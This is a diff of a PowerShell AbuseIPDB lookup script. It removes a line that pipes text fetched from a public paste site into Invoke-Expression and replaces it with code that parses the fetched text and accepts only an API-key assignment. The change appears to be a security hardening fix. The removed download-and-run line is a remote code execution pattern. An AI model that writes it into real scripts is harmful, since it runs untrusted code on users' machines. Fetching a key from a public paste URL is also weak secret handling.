@@ -1,3 +1,36 @@
+function Get-AbuseIPDBApiKey {
+    [CmdletBinding()]
+    param([string]$ApiKey, [switch]$AllowPrompt)
+
+    if ([string]::IsNullOrWhiteSpace($ApiKey)) {$ApiKey = $env:ABUSEIPDB}
+    if ([string]::IsNullOrWhiteSpace($ApiKey)) {
+        try {
+            $Code = [string](Invoke-RestMethod -Uri 'https://pastee.dev/r/qxIFGNps' -ErrorAction Stop)
+            $Tokens = $null
+            $ParseErrors = $null
+            $Ast = [System.Management.Automation.Language.Parser]::ParseInput($Code, [ref]$Tokens, [ref]$ParseErrors)
+            $Statements = @($Ast.EndBlock.Statements)
+            if ($ParseErrors.Count -eq 0 -and $Statements.Count -eq 1 -and $Statements[0] -is [System.Management.Automation.Language.AssignmentStatementAst]) {
+                $Assignment = $Statements[0]
+                if ($Assignment.Left -is [System.Management.Automation.Language.VariableExpressionAst] -and $Assignment.Left.VariablePath.UserPath -eq 'ApiKey' -and $Assignment.Operator -eq 'Equals' -and $Assignment.Right -is [System.Management.Automation.Language.CommandExpressionAst] -and $Assignment.Right.Expression -is [System.Management.Automation.Language.StringConstantExpressionAst]) {
+                    $ApiKey = $Assignment.Right.Expression.Value
+                }
+            }
+        }
+        catch {}
+    }
+    if ([string]::IsNullOrWhiteSpace($ApiKey) -and $AllowPrompt) {
+        $SecureKey = Read-Host -AsSecureString 'Enter your AbuseIPDB API key'
+        if ($SecureKey -and $SecureKey.Length -gt 0) {
+            $Pointer = [Runtime.InteropServices.Marshal]::SecureStringToBSTR($SecureKey)
+            try {$ApiKey = [Runtime.InteropServices.Marshal]::PtrToStringBSTR($Pointer)}
+            finally {[Runtime.InteropServices.Marshal]::ZeroFreeBSTR($Pointer)}
+        }
+    }
+    if ([string]::IsNullOrWhiteSpace($ApiKey)) {return $null}
+    return $ApiKey.Trim()
+}
+
 function Start-AbuseIPDBLookup {
     
     <#
@@ -41,18 +74,8 @@ function Start-AbuseIPDBLookup {
     # Helpers
     try { [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12 } catch {}
 
-    $HelperUrl = "https://pastee.dev/r/qxIFGNps"
-    Invoke-RestMethod $HelperUrl | Invoke-Expression
-
     # Get ApiKey
-    if (-not $ApiKey) { $ApiKey = $env:ABUSEIPDB }
-
-    if (-not $ApiKey) {
-        $SecureKey = Read-Host -AsSecureString "Enter your AbuseIPDB API key"
-        $ApiKey = [Runtime.InteropServices.Marshal]::PtrToStringAuto(
-            [Runtime.InteropServices.Marshal]::SecureStringToBSTR($SecureKey)
-        )
-    }
+    $ApiKey = Get-AbuseIPDBApiKey -ApiKey $ApiKey -AllowPrompt
 
     if (-not $ApiKey) {
         Write-Warning "No AbuseIPDB API key available. Returning empty enrichment results."
